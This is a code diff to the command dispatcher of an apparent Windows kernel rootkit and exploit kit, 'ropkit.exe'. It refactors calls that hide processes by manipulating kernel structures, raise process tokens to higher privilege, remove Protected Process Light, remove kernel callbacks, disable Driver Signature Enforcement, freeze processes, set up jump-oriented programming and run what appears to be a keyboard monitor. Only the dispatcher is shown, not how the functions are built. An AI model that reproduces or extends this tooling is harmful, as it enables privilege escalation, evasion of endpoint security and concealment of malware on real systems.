@@ -1,6 +1,6 @@
 #include <iostream>
 #include <string>
-#include "global.h"
+#include "kit.h"
 using namespace std;
 void displayhelp();
 Kit* ExploitKit = nullptr;
@@ -21,8 +21,6 @@ int main(int argc, char** argv) {
     }
     string s1, s2, s3;
     char* fake_argv[4];
-
-
 
     displayhelp();
 
@@ -47,14 +45,11 @@ int main(int argc, char** argv) {
             fake_argv[3] = (char*)s3.c_str();
             argv = fake_argv;
         }
-
-
-
         UINT64 eprocesslocation = driver.GetEPROCESS();
         if (eprocesslocation == 0)
         {
             printf("Need to run as admin, you do not provide an EPROCESS struct. Finding struct now.\n");
-            eprocesslocation = admineprocess(driver, offsets);
+            eprocesslocation = ExploitKit->admineprocess(); // i dont need the return here  but I need the upgrade
         }
 
 
@@ -69,28 +64,28 @@ int main(int argc, char** argv) {
         else if (mode == "hide" && argc == 3) {
             int pid = stoi(argv[2]);
             printf("[+] If you are going to upgrade token, ensure you use upaddr with the following address.\n");
-            UINT64 eprocess = getprocessbypid(driver, pid, offsets); //token here too
+            UINT64 eprocess = ExploitKit->getprocessbypid(pid); //token here too
             printf("patch by running: .\\ropkit.exe unhide %llx\n", eprocess);
             printf("or upgrade the same pid by running .\\ropkit.exe upaddr %llx\n", eprocess);
-            hideprocessbypid(driver, pid, offsets); //token here too
+            ExploitKit->hideprocessbypid(pid); //token here too
         }
 
 
         else if (mode == "unhide" && argc == 3) {
             UINT64 addr = stoull(argv[2], nullptr, 16);
-            unhidebyaddr(driver, addr, offsets);
+            ExploitKit->unhidebyaddr(addr);
             printf("patched! \n");
         }
 
         else if (mode == "upgrade" && argc == 3) {
             int pid = stoi(argv[2]);
-            tokenupgrader(driver, pid, offsets);
+            ExploitKit->tokenupgrader(pid);
             return 0;
         }
 
         else if (mode == "upaddr" && argc == 3) {
             UINT64 addr = stoull(argv[2], nullptr, 16);
-            tokenupgradebyaddr(driver, addr, offsets);
+            ExploitKit->tokenupgradebyaddr(addr);
             return 0;
         }
 
@@ -112,15 +107,15 @@ int main(int argc, char** argv) {
         }
         else if (mode == "ppl") {
             UINT64 pid = stoi(argv[2]);
-            removeppl(driver, pid, offsets);
+            ExploitKit->removeppl(pid);
         }
         else if (mode == "freeze") {
             UINT64 pid = stoi(argv[2]);
-            FreezeProcess(driver, pid, offsets);
+            ExploitKit->FreezeProcess(pid);
         }
         else if (mode == "unfreeze") {
             UINT64 pid = stoi(argv[2]);
-            UnfreezeProcess(driver, pid, offsets);
+            ExploitKit->UnfreezeProcess(pid);
         }
         else if (mode == "jop") { //this one spawns a zombie process, so i need this. dont do this on a network drive!
             argv[1] = (char*)"bot";
@@ -129,8 +124,8 @@ int main(int argc, char** argv) {
         }
         else if (mode == "bot") {
             DWORD pid = stoi(argv[2]);
-            UINT64 eprocess = getprocessbypid(driver, pid, offsets);
-            setupjop(driver, offsets, eprocess);
+            UINT64 target = ExploitKit->getprocessbypid(pid);
+            ExploitKit->setupjop(target);
         }
         else if (mode == "key") {
             RunHardwareDkomMonitor(driver, offsets);
@@ -139,7 +134,7 @@ int main(int argc, char** argv) {
             removecallback(driver, offsets);
         }
         else if (mode == "dse") {
-            initoffset(driver, offsets, 0); //loads necessary offsets for this one, it lags so i seperated this --this was a lot of effort lol
+            ExploitKit->InitDSE();
             DisableDSE(driver, offsets);
         }
         else if (mode == "exit") {
